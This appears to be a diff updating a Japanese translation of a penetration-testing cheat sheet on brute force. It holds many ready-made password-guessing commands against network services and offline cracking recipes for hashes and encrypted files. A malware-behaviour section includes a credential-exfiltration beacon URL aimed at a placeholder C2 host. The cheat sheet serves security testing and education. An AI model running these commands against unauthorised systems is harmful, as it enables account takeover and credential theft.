@@ -1,10 +1,10 @@
-# Brute Force - チートシート
+# <span class="translation-source-anchor" id="brute-force---cheatsheet"></span>ブルートフォース - チートシート
 
 {{#include ../banners/hacktricks-training.md}}
 
-## デフォルト認証情報
+## <span class="translation-source-anchor" id="default-credentials"></span>デフォルトの認証情報
 
-使用されている技術のデフォルト認証情報を**Googleで検索**するか、**次のリンクを試してください**。
+**Googleで検索**して、使用されている技術のデフォルト認証情報を調べるか、**こちらのリンクを試してください**：
 
 - [**https://github.com/ihebski/DefaultCreds-cheat-sheet**](https://github.com/ihebski/DefaultCreds-cheat-sheet)
 - [**http://www.phenoelit.org/dpl/dpl.html**](http://www.phenoelit.org/dpl/dpl.html)
@@ -19,11 +19,11 @@
 - [**https://many-passwords.github.io/**](https://many-passwords.github.io)
 - [**https://theinfocentric.com/**](https://theinfocentric.com/)
 
-## **独自の辞書を作成する**
+## <span class="translation-source-anchor" id="create-your-own-dictionaries"></span>**独自の辞書を作成する**
 
-ターゲットについてできるだけ多くの情報を集め、カスタム辞書を生成します。役立つ可能性のあるツール：
+ターゲットについてできるだけ多くの情報を集め、カスタム辞書を生成します。役立つツール：
 
-### Crunch
+### <span class="translation-source-anchor" id="crunch"></span>クランチ
 
 ```bash
 crunch 4 6 0123456789ABCDEF -o crunch1.txt #From length 4 to 6 using that alphabet
@@ -36,7 +36,7 @@ crunch 4 4 -f /usr/share/crunch/charset.lst mixalpha # Only length 4 using chars
 crunch 6 8 -t ,@@^^%%
 ```
 
-### Webサイトベースのワードリスト
+### <span class="translation-source-anchor" id="website-based-wordlists"></span>Webサイトベースのワードリスト
 
 ```bash
 # Cewl gets words from the victims page
@@ -51,7 +51,7 @@ cat /path/to/js-urls.txt | python3 getjswords.py
 
 ### [CUPP](https://github.com/Mebus/cupp)
 
-被害者について知っている情報（名前、日付など）を基にパスワードを生成します。
+被害者に関する知識（名前、日付など）に基づいてパスワードを生成
 
 ```
 python3 cupp.py -h
@@ -59,7 +59,7 @@ python3 cupp.py -h
 
 ### [Wister](https://github.com/cycurity/wister)
 
-単語のリストを指定すると、その単語から複数のバリエーションを作成できるwordlist生成ツールです。特定のターゲットに合わせた、独自の最適なwordlistを作成できます。
+単語のセットを指定すると、それぞれの単語から複数のバリエーションを作成できるワードリスト生成ツールです。特定のターゲットに適した、独自の理想的なワードリストを作成できます。
 
 ```bash
 python3 wister.py -w jane doe 2022 summer madrid 1998 -c 1 2 3 4 5 -o wordlist.lst
@@ -82,7 +82,7 @@ Finished in 0.920s.
 
 ### [pydictor](https://github.com/LandGrey/pydictor)
 
-### Wordlists
+### <span class="translation-source-anchor" id="wordlists"></span>ワードリスト
 
 - [**https://github.com/danielmiessler/SecLists**](https://github.com/danielmiessler/SecLists)
 - [**https://github.com/Dormidera/WordList-Compendium**](https://github.com/Dormidera/WordList-Compendium)
@@ -95,19 +95,19 @@ Finished in 0.920s.
 - [**https://hashkiller.io/listmanager**](https://hashkiller.io/listmanager)
 - [**https://github.com/Karanxa/Bug-Bounty-Wordlists**](https://github.com/Karanxa/Bug-Bounty-Wordlists)
 
-## インターネット全体を対象とするbruteforcerのワークフロー（Goベースのスキャナーから得られた教訓）
+## <span class="translation-source-anchor" id="internet-wide-bruteforcer-workflow-lessons-from-go-based-scanners"></span>インターネット全域を対象としたブルートフォースのワークフロー（Goベースのスキャナーから得た教訓）
 
-GoBruteforcerマルウェアのスキャンワークフローでは、次の動作が確認されました。正確な値はサンプル固有です。<sup>[[1]](#references)</sup>
+GoBruteforcerマルウェアのスキャンワークフローでは、以下の動作が確認されました。正確な値はサンプルごとに異なります。<sup>[[1]](#references)</sup>
 
-- **アーキテクチャに合わせて調整されたワーカープール**を維持する（例: `x86_64/arm64`では同時に95ワーカー、`i686`では85、`armv5tel`では35、その他のアーキテクチャではデフォルトで50）。アクティブなワーカーを毎秒確認し、目標数を下回った場合は補充する。各ワーカーは終了する前に、最大1つのターゲットIPを処理する。
-- **ランダムなパブリックIPv4アドレス**を生成する一方、明らかにルーティング不可能な範囲と、運用者が対象外にしている一部の範囲を除外する。RFC1918、`100.64.0.0/10`、`127.0.0.0/8`、`0.0.0.0/8`、`169.254.0.0/16`、`198.18.0.0/15`、マルチキャストの`>=224.0.0.0/4`、クラウドの多い`/8`（`3/15/16/56`）、DoD関連の`/8`（`6/7/11/21/22/26/28/29/30/33/55/214/215`）。
-- 短いタイムアウト（約2秒）で**サービスポートをプローブ**してから、**平文ログイン**（FTP/21、MySQL/3306、Postgres/5432、HTTP/80経由のphpMyAdmin）を試みる。C2からの認証情報取得に失敗した場合は、小規模な組み込み認証情報リストにフォールバックする。
-- `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>`のような小さなHTTP GETビーコンを使って**発見した情報を流出させる**（サービスコードは`1=PMA`、`2=MySQL`、`3=FTP`、`4=Postgres`など）。一般的なブラウザーのUser-Agentを使い回して、通常の通信に紛れ込ませる。
-- phpMyAdminのsprayでは、`GET /index.php?lang=en`で80前後の有力なパスを試し、PMAの目印（`pmahomme`テーマ、`phpmyadmin.css`、`navigation.php`）を検出し、`codemirror.css?v=X.Y.Z`を解析して認証方法を切り替える。バージョンが`<4.9`の場合はGETパラメーター`pma_username`/`pma_password`を受け付け、`>=4.9`の場合は`server=1`、CSRFの`token`、同じ認証情報を使ってPOSTする。
+- **アーキテクチャに合わせたワーカープール**を維持します（たとえば、`x86_64/arm64`では同時に95ワーカー、`i686`では85、`armv5tel`では35、その他のアーキテクチャではデフォルトで50）。アクティブなワーカーを毎秒確認し、目標数を下回った場合は補充します。各ワーカーは終了前に最大1つのターゲットIPを処理します。
+- **ランダムなパブリックIPv4アドレス**を生成しますが、明らかにルーティング不能な範囲や、オペレーターが避ける特定の範囲を除外します。RFC1918、`100.64.0.0/10`、`127.0.0.0/8`、`0.0.0.0/8`、`169.254.0.0/16`、`198.18.0.0/15`、マルチキャスト`>=224.0.0.0/4`、クラウド事業者の保有が多い`/8`（`3/15/16/56`）と、米国国防総省に関連する`/8`（`6/7/11/21/22/26/28/29/30/33/55/214/215`）。
+- **サービスのポートを短いタイムアウト（約2秒）で確認**してから、**平文でのログイン**（FTP/21、MySQL/3306、Postgres/5432、HTTP/80経由のphpMyAdmin）を試します。C2からの認証情報取得に失敗した場合は、**小規模な組み込み認証情報リスト**にフォールバックします。
+- 共通のブラウザーUser-Agentを再利用して通信に紛れ込みながら、`http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>`のような小さなHTTP GETビーコンを使って**認証成功の情報を外部へ送信**します（サービスコードは`1=PMA`、`2=MySQL`、`3=FTP`、`4=Postgres`など）。
+- **phpMyAdminへのパスワードスプレー**では、`GET /index.php?lang=en`を使って可能性の高い約80個のパスをブルートフォースし、PMAの目印（`pmahomme`テーマ/`phpmyadmin.css`/`navigation.php`）を検出します。また、`codemirror.css?v=X.Y.Z`を解析し、バージョンに応じて認証方式を切り替えます：バージョン`<4.9`ではGETパラメーター`pma_username`/`pma_password`を受け付けます。バージョン`>=4.9`では、`server=1`、CSRF用の`token`、同じ認証情報を使ってPOSTします。
 
-## サービス
+## <span class="translation-source-anchor" id="services"></span>サービス
 
-サービス名のアルファベット順。
+サービス名のアルファベット順に並んでいます。
 
 ### AFP
 
@@ -127,7 +127,7 @@ msf> run
 nmap --script ajp-brute -p 8009 <IP>
 ```
 
-### AMQP (ActiveMQ、RabbitMQ、Qpid、JORAM、Solace)
+### <span class="translation-source-anchor" id="amqp-activemq-rabbitmq-qpid-joram-and-solace"></span>AMQP（ActiveMQ、RabbitMQ、Qpid、JORAM、Solace）
 
 ```bash
 legba amqp --target localhost:5672 --username admin --password data/passwords.txt [--amql-ssl]
@@ -177,11 +177,11 @@ medusa -u root -P 500-worst-passwords.txt -h <IP> -M ftp
 legba ftp --username admin --password wordlists/passwords.txt --target localhost:21
 ```
 
-### HTTP汎用ブルートフォース
+### <span class="translation-source-anchor" id="http-generic-brute"></span>HTTP汎用ブルートフォース
 
 #### [**WFuzz**](../pentesting-web/web-tool-wfuzz.md)
 
-### HTTP Basic認証
+### <span class="translation-source-anchor" id="http-basic-auth"></span>HTTP基本認証
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst sizzle.htb.local http-get /certsrv/
@@ -197,16 +197,16 @@ legba http.ntlm1 --domain example.org --workstation client --username admin --pa
 legba http.ntlm2 --domain example.org --workstation client --username admin --password wordlists/passwords.txt --target https://localhost:8888/
 ```
 
-### HTTP - POSTフォーム
+### <span class="translation-source-anchor" id="http---post-form"></span>HTTP - POSTフォーム
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst domain.htb  http-post-form "/path/index.php:name=^USER^&password=^PASS^&enter=Sign+in:Login name or password is incorrect" -V
 # Use https-post-form mode for https
 ```
 
-HTTPSの場合は、「http-post-form」から「**https-post-form」に変更する必要があります
+http**s**の場合は、「http-post-form」から「**https-post-form」に変更する必要があります。**
 
-### **HTTP - CMS --** (W)ordpress、(J)oomla、(D)rupal、または (M)oodle
+### <span class="translation-source-anchor" id="http---cms----wordpress-joomla-or-drupal-or-moodle"></span>**HTTP - CMS --** WordPress、Joomla、Drupal、Moodle
 
 ```bash
 cmsmap -f W/J/D/M -u a -p a https://wordpress.com
@@ -345,13 +345,13 @@ nmap --script oracle-brute -p 1521 --script-args oracle-brute.sid=<SID> <IP>
 legba oracle --target localhost:1521 --oracle-database SYSTEM --username admin --password data/passwords.txt
 ```
 
-**oracle_login**を**patator**で使用するには、次のものを**インストール**する必要があります:
+**oracle_login**を**patator**で使用するには、以下を**インストール**する必要があります:
 
 ```bash
 pip3 install cx_Oracle --upgrade
 ```
 
-[オフラインOracleSQL hash bruteforce](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**versions 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** and **11.2.0.3**):
+[OracleSQLハッシュのオフラインブルートフォース](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force)（**バージョン11.1.0.6、11.1.0.7、11.2.0.1、11.2.0.2**および**11.2.0.3**）:
 
 ```bash
  nmap -p1521 --script oracle-brute-stealth --script-args oracle-brute-stealth.sid=DB11g -n 10.11.21.30
@@ -384,7 +384,7 @@ legba pgsql --username admin --password wordlists/passwords.txt --target localho
 
 ### PPTP
 
-インストールするには、[https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/) から `.deb` パッケージをダウンロードできます。
+インストールするには、[https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)から`.deb`パッケージをダウンロードできます
 
 ```bash
 sudo dpkg -i thc-pptp-bruter*.deb #Install the package
@@ -410,7 +410,7 @@ legba redis --target localhost:6379 --username admin --password data/passwords.t
 
 ### Rexec
 
-パスワード認証を使用する Rexec サービスの動作については、[Pentesting Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md) を参照してください。
+パスワード認証を使用するRexecサービスの動作については、[Rexecのペンテスト（512/TCP）](../network-services-pentesting/512-pentesting-rexec.md)を参照してください。
 
 ```bash
 hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
@@ -418,7 +418,7 @@ hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
 
 ### Rlogin
 
-信頼済みホスト認証とターミナルアクセスについては、[Pentesting Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp)を参照してください。
+信頼済みホスト認証とターミナルアクセスについては、[Rloginのペンテスト（513/TCP）](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp)を参照してください。
 
 ```bash
 hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
@@ -426,7 +426,7 @@ hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
 
 ### Rsh
 
-trusted-host認証とリモートコマンドについては、[Pentesting Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp)を参照してください。
+信頼済みホスト認証とリモートコマンドについては、[Rshのペンテスト（514/TCP）](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp)を参照してください。
 
 ```bash
 hydra -L <Username_list> rsh://<Victim_IP> -v -V
@@ -517,13 +517,13 @@ legba ssh --username admin --password wordlists/passwords.txt --target localhost
 legba ssh --username admin --password '@/some/path/*' --ssh-auth-mode key --target localhost:22
 ```
 
-#### 弱い SSH keys / Debian の予測可能な PRNG
+#### <span class="translation-source-anchor" id="weak-ssh-keys--debian-predictable-prng"></span>脆弱なSSH鍵／Debianの予測可能なPRNG
 
-一部のシステムには、暗号素材の生成に使われるランダムシードに既知の欠陥があります。その結果、keyspace が大幅に縮小し、[snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute) などのツールでbruteforcedできる場合があります。[g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh) のように、事前生成された弱い鍵のセットも利用できます。
+一部のシステムでは、暗号素材の生成に使われる乱数シードに既知の欠陥があります。その結果、鍵空間が大幅に縮小し、[snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute)などのツールで総当たり攻撃が可能になる場合があります。[g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh)など、事前生成された脆弱な鍵のセットも利用できます。
 
-### STOMP（ActiveMQ、RabbitMQ、HornetQ、OpenMQ）
+### <span class="translation-source-anchor" id="stomp-activemq-rabbitmq-hornetq-and-openmq"></span>STOMP（ActiveMQ、RabbitMQ、HornetQ、OpenMQ）
 
-STOMPテキストプロトコルは広く使われているメッセージングプロトコルであり、RabbitMQ、ActiveMQ、HornetQ、OpenMQなどの一般的なメッセージキューイングサービスとのシームレスな通信と連携を可能にします。メッセージの交換やさまざまなメッセージング操作を行うための、標準化された効率的な手段を提供します。
+STOMPテキストプロトコルは、RabbitMQ、ActiveMQ、HornetQ、OpenMQなどの一般的なメッセージキューサービスとの**シームレスな通信と連携を可能にする**、広く利用されているメッセージングプロトコルです。メッセージの交換やさまざまなメッセージング操作を行うための、標準化された効率的な方法を提供します。
 
 ```bash
 legba stomp --target localhost:61613 --username admin --password data/passwords.txt
@@ -563,30 +563,30 @@ set RHOSTS <ip>
 set PASS_FILE /usr/share/metasploit-framework/data/wordlists/passwords.lst
 ```
 
-### Winrm
+### WinRM
 
 ```bash
 crackmapexec winrm <IP> -d <Domain Name> -u usernames.txt -p passwords.txt
 ```
 
 
-## ローカル
+## <span class="translation-source-anchor" id="local"></span>ローカル
 
-### オンラインクラックデータベース
+### <span class="translation-source-anchor" id="online-cracking-databases"></span>オンラインのクラッキングデータベース
 
-- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 & SHA1)
-- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (ESS/SSPの有無を問わないMSCHAPv2/PPTP-VPN/NetNTLMv1、および任意のchallenge値に対応)
-- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (ハッシュ、WPA2キャプチャ、MSOffice・ZIP・PDFなどのアーカイブ)
-- [https://crackstation.net/](https://crackstation.net) (ハッシュ)
-- [https://md5decrypt.net/](https://md5decrypt.net) (MD5)
-- [https://gpuhash.me/](https://gpuhash.me) (ハッシュおよびファイルハッシュ)
-- [https://hashes.org/search.php](https://hashes.org/search.php) (ハッシュ)
-- [https://www.cmd5.org/](https://www.cmd5.org) (ハッシュ)
-- [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker) (MD5、NTLM、SHA1、MySQL5、SHA256、SHA512)
-- [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html) (MD5)
+- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?)（MD5およびSHA1）
+- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php)（MSCHAPv2／PPTP-VPN／NetNTLMv1。ESS／SSPの有無を問わず、任意のチャレンジ値に対応）
+- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com)（ハッシュ、WPA2キャプチャ、MS Office・ZIP・PDFなどのアーカイブ）
+- [https://crackstation.net/](https://crackstation.net)（ハッシュ）
+- [https://md5decrypt.net/](https://md5decrypt.net)（MD5）
+- [https://gpuhash.me/](https://gpuhash.me)（ハッシュおよびファイルハッシュ）
+- [https://hashes.org/search.php](https://hashes.org/search.php)（ハッシュ）
+- [https://www.cmd5.org/](https://www.cmd5.org)（ハッシュ）
+- [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker)（MD5、NTLM、SHA1、MySQL5、SHA256、SHA512）
+- [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html)（MD5）
 - [http://reverse-hash-lookup.online-domain-tools.com/](http://reverse-hash-lookup.online-domain-tools.com)
 
-Hashをbrute forceしようとする前に、こちらを確認してください。
+ハッシュの総当たりを試す前に、こちらを確認してください。
 
 ### ZIP
 
@@ -606,9 +606,9 @@ hashcat.exe -m 13600 -a 0 .\hashzip.txt .\wordlists\rockyou.txt
 .\hashcat.exe -m 13600 -i -a 0 .\hashzip.txt #Incremental attack
 ```
 
-#### 既知平文 ZIP 攻撃
+#### <span class="translation-source-anchor" id="known-plaintext-zip-attack"></span>既知平文ZIP攻撃
 
-暗号化前のストリームのうち、連続する8バイトを含む少なくとも12バイトが分かっている場合、**ZipCrypto** エントリに対して [`bkcrack`](https://github.com/kimci86/bkcrack) を使用します。stored エントリでは、元のファイルのバイト列がそのままストリームとして公開されます。DEFLATE エントリの場合、元のファイルが分かっているだけでは不十分です。この攻撃には、圧縮方式と設定に依存する一致した圧縮バイト列が必要です。`bkcrack` は内部キーを復元します。元のパスワードの復元は任意です。<sup>[[16]](#references)[[17]](#references)</sup> ZIP の構造を調べるには、[ZIP tricks](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) を参照してください。
+暗号化前のストリームのうち、連続する8バイトを含む少なくとも12バイトがわかっている場合は、**ZipCrypto**で暗号化されたエントリに[`bkcrack`](https://github.com/kimci86/bkcrack)を使用します。無圧縮のエントリでは、元のファイルのバイト列がそのままストリームとして現れます。DEFLATEエントリの場合、元のファイルがわかっているだけでは不十分です。攻撃には一致する圧縮バイト列が必要で、それは圧縮ソフトと設定によって異なります。`bkcrack`は内部鍵を復元します。元のパスワードの復元は必須ではありません。<sup>[[16]](#references)[[17]](#references)</sup> ZIPの構造を調べるには[ZIPのトリック](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md)を参照してください。
 
 ```bash
 bkcrack -L encrypted.zip  # identify ZipCrypto and Store/Deflate entries
@@ -644,9 +644,9 @@ sudo apt-get install qpdf
 qpdf --password=<PASSWORD> --decrypt encrypted.pdf plaintext.pdf
 ```
 
-### PDF Owner パスワード
+### <span class="translation-source-anchor" id="pdf-owner-password"></span>PDFの所有者パスワード
 
-PDF Owner パスワードを crack する方法はこちらを確認してください: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
+PDFの所有者パスワードを解読するには、こちらを確認してください：[https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
 
 ### JWT
 
@@ -662,7 +662,7 @@ python jwt2john.py eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJkYXRhIjoie1widXNlcm5h
 john jwt.john #It does not work with Kali-John
 ```
 
-### NTLM cracking
+### <span class="translation-source-anchor" id="ntlm-cracking"></span>NTLMの解読
 
 ```bash
 Format:USUARIO:ID:HASH_LM:HASH_NT:::
@@ -670,7 +670,7 @@ john --wordlist=/usr/share/wordlists/rockyou.txt --format=NT file_NTLM.hashes
 hashcat -a 0 -m 1000 --username file_NTLM.hashes /usr/share/wordlists/rockyou.txt --potfile-path salida_NT.pot
 ```
 
-### Keepass
+### KeePass
 
 ```bash
 sudo apt-get install -y kpcli #Install keepass tools like keepass2john
@@ -680,7 +680,7 @@ keepass2john -k <file-password> file.kdbx > hash # The keepass is also using a f
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
 ```
 
-### Keberoasting
+### <span class="translation-source-anchor" id="keberoasting"></span>Kerberoasting
 
 ```bash
 john --format=krb5tgs --wordlist=passwords_kerb.txt hashes.kerberoast
@@ -688,11 +688,11 @@ hashcat -m 13100 --force -a 0 hashes.kerberoast passwords_kerb.txt
 ./tgsrepcrack.py wordlist.txt 1-MSSQLSvc~sql01.medin.local~1433-MYDOMAIN.LOCAL.kirbi
 ```
 
-### Lucks イメージ
+### <span class="translation-source-anchor" id="lucks-image"></span>LUKSイメージ
 
-#### 手法 1
+#### <span class="translation-source-anchor" id="method-1"></span>方法1
 
-インストール: [https://github.com/glv2/bruteforce-luks](https://github.com/glv2/bruteforce-luks)
+インストール：[https://github.com/glv2/bruteforce-luks](https://github.com/glv2/bruteforce-luks)
 
 ```bash
 bruteforce-luks -f ./list.txt ./backup.img
@@ -701,7 +701,7 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-#### 方法 2
+#### <span class="translation-source-anchor" id="method-2"></span>方法2
 
 ```bash
 cryptsetup luksDump backup.img #Check that the payload offset is set to 4096
@@ -712,9 +712,9 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-別の Luks BF チュートリアル: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
+LUKSの総当たり攻撃に関する別のチュートリアル：[http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
 
-### Mysql
+### MySQL
 
 ```bash
 #John hash format
@@ -722,7 +722,7 @@ mount /dev/mapper/mylucksopen /mnt
 dbuser:$mysqlna$112233445566778899aabbccddeeff1122334455*73def07da6fba5dcc1b19c918dbd998e0d1f3f9d
 ```
 
-### PGP/GPG秘密鍵
+### <span class="translation-source-anchor" id="pgpgpg-private-key"></span>PGP/GPG秘密鍵
 
 ```bash
 gpg2john private_pgp.key #This will generate the hash and save it in a file
@@ -733,16 +733,16 @@ john --wordlist=/usr/share/wordlists/rockyou.txt ./hash
 
 <figure><img src="../images/image (663).png" alt=""><figcaption></figcaption></figure>
 
-### DPAPI Master Key
+### <span class="translation-source-anchor" id="dpapi-master-key"></span>DPAPI マスターキー
 
-[https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py)を使い、その後johnを実行します
+[https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py)を使ってから john を実行
 
-### Open Office パスワード保護された列
+### <span class="translation-source-anchor" id="open-office-pwd-protected-column"></span>パスワードで保護された列を含む Open Office ファイル
 
-パスワードで保護された列があるxlsxファイルを持っている場合、保護を解除できます：
+パスワードで保護された列を含む xlsx ファイルがある場合、保護を解除できます。
 
-- **Google Driveにアップロード**すると、パスワードは自動的に削除されます
-- 手動で**削除**するには：
+- **Google ドライブにアップロード**すると、パスワードが自動的に削除されます
+- **手動で**削除するには、**次の手順に従います**:
 
 ```bash
 unzip file.xlsx
@@ -753,7 +753,7 @@ hashValue="hFq32ZstMEekuneGzHEfxeBZh3hnmO9nvv8qVHV8Ux+t+39/22E3pfr8aSuXISfrRV9UV
 zip -r file.xls .
 ```
 
-### PFX証明書
+### <span class="translation-source-anchor" id="pfx-certificates"></span>PFX 証明書
 
 ```bash
 # From https://github.com/Ridter/p12tool
@@ -762,35 +762,35 @@ zip -r file.xls .
 crackpkcs12 -d /usr/share/wordlists/rockyou.txt ./cert.pfx
 ```
 
-## ツール
+## <span class="translation-source-anchor" id="tools"></span>ツール
 
 **ハッシュの例:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
 
-### Hash-identifier
+### <span class="translation-source-anchor" id="hash-identifier"></span>ハッシュ識別ツール
 
 ```bash
 hash-identifier
 > <HASH>
 ```
 
-### ワードリスト
+### <span class="translation-source-anchor" id="wordlists-1"></span>ワードリスト
 
 - **Rockyou**
 - [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
 - [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
 - [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
-### **ワードリスト生成ツール**
+### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**ワードリスト生成ツール**
 
-- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** ベース文字、キーマップ、ルートを設定できる高度なキーボードウォーク生成ツール。
+- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** ベース文字、キーマップ、入力経路を設定できる高度なキーボードウォーク生成ツール。
 
 ```bash
 kwp64.exe basechars\custom.base keymaps\uk.keymap routes\2-to-10-max-3-direction-changes.route -o D:\Tools\keywalk.txt
 ```
 
-### John mutation
+### <span class="translation-source-anchor" id="john-mutation"></span>John の変異
 
-_**/etc/john/john.conf**_ を読み、設定する。
+_**/etc/john/john.conf**_ を読み、設定してください
 
 ```bash
 john --wordlist=words.txt --rules --stdout > w_mutated.txt
@@ -799,21 +799,21 @@ john --wordlist=words.txt --rules=all --stdout > w_mutated.txt #Apply all rules
 
 ### Hashcat
 
-#### Hashcat attacks
+#### <span class="translation-source-anchor" id="hashcat-attacks"></span>Hashcat の攻撃
 
-- **Wordlist attack** (`-a 0`) with rules
+- ルールを使った**ワードリスト攻撃**（`-a 0`）
 
-**Hashcat**には、ルールを含む**フォルダ**があらかじめ用意されていますが、[**こちらで他の興味深いルールを見つけることができます**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules)。
+**Hashcat**には、すでに**ルールを含むフォルダー**が付属していますが、[**ほかにも興味深いルールはこちらで見つかります**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules)。
 
 ```
 hashcat.exe -a 0 -m 1000 C:\Temp\ntlm.txt .\rockyou.txt -r rules\best64.rule
 ```
 
-#### ルールファイルの説明とプロファイリング
+#### <span class="translation-source-anchor" id="explain-and-profile-rule-files"></span>ルールファイルの説明とプロファイリング
 
-Hashcat rulesはopcodeを左から右に実行します。位置0で処理する操作は誤読しやすいので注意してください。`^e ^h ^t`はまず`e`、次に`h`、最後に`t`を先頭に追加するため、`password`は`thepassword`に変わります。置換は大文字と小文字を区別したバイト比較なので、たとえば`sa@`のようなルールは大文字の`A`には何も作用しません。見慣れないルールにGPU時間を費やす前に、代表的な小文字、大文字、大小文字混在のbasewordでテストしてください。<sup>[[6]](#references)[[9]](#references)</sup>
+Hashcatのルールは、オペコードを左から右へ実行します。位置0に作用する操作は読み違えやすいので注意してください。`^e ^h ^t`は`e`、次に`h`、さらに`t`を先頭に追加するため、`password`を`thepassword`に変えます。置換は大文字と小文字を区別するバイト比較なので、`sa@`のようなルールは、大文字の`A`には何も作用しません。使い慣れていないルールは、GPU時間を費やす前に、代表的な小文字、大文字、大小文字混在のベースワードでテストしてください。<sup>[[6]](#references)[[9]](#references)</sup>
 
-[HashcatRosetta](https://github.com/bandrel/HashcatRosetta)を使うと、候補が変化する各段階を確認でき、ルールファイル全体のopcode分布を集計できます。opcodeの静的カウントから、そのファイルが主に文字の追加、先頭への追加、置換、切り詰めのどれを行うかが分かります。これだけでルールがパスワードをcrackできるとは限りませんが、ターゲット集団で観測されたパスワードのパターンに合うルールセットを選ぶのに役立ちます。<sup>[[6]](#references)[[9]](#references)</sup>
+[HashcatRosetta](https://github.com/bandrel/HashcatRosetta)では、中間候補をすべて表示したり、ルールファイル全体のオペコード分布を要約したりできます。静的なオペコード数を調べると、ファイル内のルールが主に文字の追加、先頭への追加、置換、切り詰めのどれを行うかが分かります。ルールがパスワードを破れると証明するものではありませんが、対象集団で観測されたパスワードのパターンに合うルールセットを選ぶ助けになります。<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 uv tool install git+https://github.com/bandrel/HashcatRosetta.git
@@ -821,9 +821,9 @@ hashcat-rosetta --explain '^e ^h ^t' --baseword password
 hashcat-rosetta rules.rule --analyze-rules
 ```
 
-#### debug logsで冗長なルールを削減する
+#### <span class="translation-source-anchor" id="reduce-redundant-rules-with-debug-logs"></span>デバッグログで冗長なルールを減らす
 
-Hashcatのdebug modeは、ルールによる変換を通常のステータスや結果の出力とは別に記録します。モード`4`は`baseword:rule:candidate`を出力し、モード`5`は元のwordlistを追加します。常に`--debug-file`を明示的に指定してください。指定しない場合、Hashcatはプロファイルディレクトリ内の`hashcat.debugfile`を開きます。また、stdoutをリダイレクトしても、これらの記録ではなくコンソール出力が取得されます。debug fileは追記モードで開かれるため、新たに測定する前に古いファイルを削除またはローテーションしてください。また、平文のbasewordと候補が含まれるため、ファイルを保護してください。<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
